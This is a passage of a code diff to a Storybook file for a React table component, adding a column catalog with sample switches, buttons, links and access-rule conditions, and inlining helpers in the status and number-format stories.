+      width: [96, 96, 96],
+      growth: 'fixed',
+      cells: values(
+        <Switch defaultChecked aria-label='Enabled'>
+          <SwitchControl />
+        </Switch>,
+        <Switch defaultChecked aria-label='Enabled'>
+          <SwitchControl />
+        </Switch>,
+        SINGLE,
+        ALWAYS,
+        <Switch defaultChecked={false} aria-label='Enabled'>
+          <SwitchControl />
+        </Switch>,
+        <Switch defaultChecked aria-label='Enabled'>
+          <SwitchControl />
+        </Switch>,
+        <Switch defaultChecked={false} aria-label='Enabled'>
+          <SwitchControl />
+        </Switch>,
+      ),
+    },
+    // Actions
+    {
+      id: 'row-action',
+      name: 'Row button (rare)',
+      component: "Button size='small'",
+      width: [160, 160, 160],
+      growth: 'fixed',
+      cells: values(
+        <HStack gap={8}>
+          <Button variant='outline' color='neutral' size='small'>
+            Attach
+          </Button>
+          <Button variant='outline' color='neutral' size='small'>
+            Delete
+          </Button>
+        </HStack>,
+        <HStack gap={8}>
+          <Button variant='outline' color='neutral' size='small'>
+            Approve
+          </Button>
+          <Button variant='outline' color='neutral' size='small'>
+            Decline
+          </Button>
+        </HStack>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <Button variant='outline' color='neutral' size='small'>
+          Retry
+        </Button>,
+        <Button variant='outline' color='neutral' size='small'>
+          Approve
+        </Button>,
+        <Button variant='outline' color='neutral' size='small'>
+          Attach
+        </Button>,
+      ),
+    },
+    {
+      id: 'action-link',
+      name: 'Action link (rare)',
+      component: 'Link',
+      width: [140, 180, 240],
+      growth: 'content',
+      cells: values(
+        <Link size='md' href='#acl'>
+          Manage in IP ACL
+        </Link>,
+        <Link size='md' href='#issue' className='block truncate'>
+          Open the related security issue
+        </Link>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <Link size='md' href='#session'>
+          View session
+        </Link>,
+        <Link size='md' href='#send'>
+          Send now
+        </Link>,
+        <Link size='md' href='#docs'>
+          Docs
+        </Link>,
+      ),
+    },
+    // Text
+    {
+      id: 'description',
+      name: 'Description',
+      component: "Text color='secondary' truncate",
+      width: [200, 280, 420],
+      growth: 'grow',
+      cells: values(
+        <Text size='sm' color='secondary' truncate>
+          Blocks known scanners
+        </Text>,
+        <Text size='sm' color='secondary' truncate>
+          Applies to every request that reaches the checkout service from outside the corporate
+          network
+        </Text>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <Text size='sm' color='secondary' truncate>
+          Legacy rule
+        </Text>,
+        <Text size='sm' color='secondary' truncate>
+          Created by import
+        </Text>,
+        <Text size='sm' color='secondary' truncate>
+          Temporary, remove after audit
+        </Text>,
+      ),
+    },
+    {
+      id: 'condition',
+      name: 'Condition, rule',
+      component: 'Text, operator in secondary',
+      width: [240, 320, 440],
+      growth: 'content',
+      cells: values(
+        <Text size='sm' truncate>
+          /attributes/memberOf <span className='text-text-secondary'>contains</span>{' '}
+          CN=SecEng,OU=Groups
+        </Text>,
+        <Text size='sm' truncate>
+          /attributes/memberOf <span className='text-text-secondary'>contains</span>{' '}
+          CN=SecEng,OU=Groups,DC=acme,DC=com
+        </Text>,
+        SINGLE,
+        <Text size='sm' color='secondary'>
+          —
+        </Text>,
+        <Text size='sm' truncate>
+          email <span className='text-text-secondary'>ends with</span> @example.com
+        </Text>,
+        <Text size='sm' truncate>
+          source IP <span className='text-text-secondary'>in</span> 10.0.0.0/8
+        </Text>,
+        <Text size='sm' truncate>
+          risk <span className='text-text-secondary'>is</span> High
+        </Text>,
+      ),
+    },
+  ];
+
+  const columns: TableColumnDef<CatalogRow>[] = [
+    {
+      id: 'variation',
+      header: 'Value',
+      size: 180,
+      minSize: 180,
+      maxSize: 180,
+      enableSorting: false,
+      cell: renderRowLabel,
+    },
+    ...catalog.map(
+      (column): TableColumnDef<CatalogRow> => ({
+        id: column.id,
+        header: column.name,
+        size: column.width[1],
+        minSize: column.width[0],
+        maxSize: column.width[2],
+        enableSorting: false,
+        meta: {
+          align: column.align,
+          // The row menu belongs to the name: it shows on row hover and the name gives way.
+          ...(column.id === 'name' && { renderMenuAction: renderRowMenu }),
+        },
+        cell: ({ row }) =>
+          row.original.at < 0 ? renderSpec(column, row.original.at) : column.cells[row.original.at],
+      }),
+    ),
+  ];
+
+  return (
+    <Table
+      aria-label='Attribute catalog'
+      data={CATALOG_ROWS}
+      columns={columns}
+      getRowId={getId}
+      columnPinning={CATALOG_PINNING}
+      stretch={false}
+      data-testid='catalog-table'
+    />
+  );
+};
 
 interface StatusWord {
   id: string;
@@ -2197,9 +2993,16 @@ const STATUS_WORDS: StatusWord[] = [
  */
 export const Statuses: StoryFn = () => {
   const renderStatus = ({ row }: TableCellContext<StatusWord, unknown>) =>
-    row.original.icon
-      ? attention(row.original.label, row.original.color)
-      : status(row.original.label, row.original.color);
+    row.original.icon ? (
+      <Badge type='secondary' color={row.original.color}>
+        <TriangleAlert />
+        {row.original.label}
+      </Badge>
+    ) : (
+      <Badge variant='dotted' type='secondary' color={row.original.color}>
+        {row.original.label}
+      </Badge>
+    );
 
   const renderMeaning = ({ row }: TableCellContext<StatusWord, unknown>) => (
     <Text size='sm' truncate>
@@ -2213,7 +3016,9 @@ export const Statuses: StoryFn = () => {
         {row.original.replaces}
       </Text>
     ) : (
-      EMPTY
+      <Text size='sm' color='secondary'>
+        —
+      </Text>
     );
 
   const columns: TableColumnDef<StatusWord>[] = [
@@ -2298,7 +3103,12 @@ const FORMAT_RULES: FormatRule[] = [
   {
     id: 'exact',
     question: 'How many, exactly?',
-    example: partOfWhole(2475, 2475),
+    example: (
+      <Text size='sm' truncate>
+        <FormatNumber value={2475} notation='standard' typography='inherit' /> /{' '}
+        <FormatNumber value={2475} notation='standard' typography='inherit' />
+      </Text>
+    ),
     rule: 'Limits, billing, a part of a whole: every digit, with separators.',
   },
   {
@@ -2310,13 +3120,21 @@ const FORMAT_RULES: FormatRule[] = [
   {
     id: 'empty',
     question: 'No value, not applicable',
-    example: EMPTY,
+    example: (
+      <Text size='sm' color='secondary'>
+        —
+      </Text>
+    ),
     rule: 'One em dash in secondary text. Never "N/A", "None" or "Unknown".',
   },
   {
     id: 'absence',
     question: 'Absence is the answer',
-    example: muted('Never'),
+    example: (
+      <Text size='sm' color='secondary'>
+        Never
+      </Text>
+    ),
     rule: 'A muted word: "Never", "None", "No".',
   },
   {
